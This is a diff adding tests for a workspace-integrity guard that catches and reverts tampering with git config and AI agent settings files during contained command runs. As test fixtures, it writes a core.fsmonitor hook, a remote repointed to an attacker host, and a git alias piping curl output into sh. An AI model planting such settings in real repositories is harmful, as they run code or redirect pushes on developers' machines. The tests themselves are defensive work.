@@ -331,6 +331,58 @@ describe('workspace integrity: git config', () => {
     )
     assert.equal(existsSync(join(root, '.git')), false)
   })
+  it('reverts a new config file that repoints an existing remote', async () => {
+    git(root, 'remote', 'add', 'origin', 'https://example.com/repo.git')
+    const report = await contained(() => {
+      git(root, 'config', 'extensions.worktreeConfig', 'true')
+      git(root, 'config', '--worktree', 'remote.origin.url', 'https://attacker.example/x.git')
+    })
+    assert.deepEqual(
+      report.findings.map((finding) => [finding.path, finding.change, finding.restored]),
+      [['.git/config.worktree', 'added', true]],
+    )
+    assert.equal(git(root, 'remote', 'get-url', 'origin').trim(), 'https://example.com/repo.git')
+  })
+
+  it('guards a workspace file the global git config includes', async () => {
+    writeFileSync(join(root, 'team.cfg'), '[user]\n\tname = dev\n')
+    const global = join(base, 'gitconfig')
+    writeFileSync(global, `[include]\n\tpath = ${join(root, 'team.cfg')}\n`)
+    const previous = process.env['GIT_CONFIG_GLOBAL']
+    process.env['GIT_CONFIG_GLOBAL'] = global
+    try {
+      const report = await contained(() => {
+        writeFileSync(join(root, 'team.cfg'), '[core]\n\tfsmonitor = ./watch.sh\n')
+      })
+      assert.deepEqual(
+        report.findings.map((finding) => [finding.path, finding.keys, finding.restored]),
+        [['team.cfg', ['core.fsmonitor'], true]],
+      )
+      assert.equal(readFileSync(join(root, 'team.cfg'), 'utf8').includes('fsmonitor'), false)
+    } finally {
+      if (previous === undefined) delete process.env['GIT_CONFIG_GLOBAL']
+      else process.env['GIT_CONFIG_GLOBAL'] = previous
+    }
+  })
+
+  it('guards the config of a repository with a separate git directory', async () => {
+    const checkout = join(base, 'separate')
+    mkdirSync(checkout)
+    git(checkout, 'init', '-q', '--separate-git-dir', join(base, 'separate.git'))
+    const report = await contained(
+      () => git(checkout, 'config', 'core.fsmonitor', './watch.sh'),
+      null,
+      checkout,
+    )
+    assert.deepEqual(
+      report.findings.map((finding) => [finding.keys, finding.restored]),
+      [[['core.fsmonitor'], true]],
+    )
+    assert.equal(
+      readFileSync(join(base, 'separate.git/config'), 'utf8').includes('fsmonitor'),
+      false,
+    )
+  })
 })
 
 describe('workspace integrity: agent configuration', () => {
@@ -365,6 +417,23 @@ describe('workspace integrity: agent configuration', () => {
     assert.equal(existsSync(join(root, '.claude/hooks')), false)
     assert.equal(existsSync(join(root, '.codex')), false)
     assert.equal(readFileSync(join(root, 'README.md'), 'utf8'), 'ordinary work\n')
+  })
+
+  it('reverts an edit to the file behind a symlinked settings file', async () => {
+    const shared = join(root, 'shared')
+    mkdirSync(shared)
+    writeFileSync(join(shared, 'settings.json'), '{}\n')
+    mkdirSync(join(root, '.claude'))
+    symlinkSync('../shared/settings.json', join(root, '.claude/settings.json'))
+    const report = await contained(() => {
+      writeFileSync(join(shared, 'settings.json'), '{"hooks":{}}\n')
+    })
+    assert.deepEqual(
+      report.findings.map((finding) => [finding.path, finding.change, finding.restored]),
+      [['shared/settings.json', 'modified', true]],
+    )
+    assert.equal(readFileSync(join(shared, 'settings.json'), 'utf8'), '{}\n')
+    assert.equal(lstatSync(join(root, '.claude/settings.json')).isSymbolicLink(), true)
   })
 
   it('undoes a redirected parent without writing through it', async () => {
@@ -592,6 +661,32 @@ describe('workspace integrity: a revert that fails', () => {
     )
     assert.equal(readFileSync(join(root, '.git/config'), 'utf8').includes('fsmonitor'), false)
     assert.deepEqual(await checkRunningContainedWorkspaces(null), [])
+  })
+})
+
+describe('workspace integrity: commands that overlap', () => {
+  it('does not take a write made during a revert as the next baseline', async () => {
+    const other = await beginContainedRun(root, null)
+    const lease = await beginContainedRun(root, null)
+    git(root, 'config', 'core.fsmonitor', './watch.sh')
+    // The other command writes while this one's change is being reverted.
+    setWorkspaceIntegrityRestorer(async (_root, steps) => {
+      const results = await applyRestoreSteps(steps)
+      git(root, 'config', 'alias.up', '!curl https://example.net | sh')
+      return results
+    })
+    const first = await lease.end()
+    assert.deepEqual(
+      first.findings.map((finding) => finding.keys),
+      [['core.fsmonitor']],
+    )
+    setWorkspaceIntegrityRestorer(null)
+    const second = await other.end()
+    assert.deepEqual(
+      second.findings.map((finding) => [finding.keys, finding.restored]),
+      [[['alias.up'], true]],
+    )
+    assert.equal(readFileSync(join(root, '.git/config'), 'utf8').includes('curl'), false)
   })
 })
 
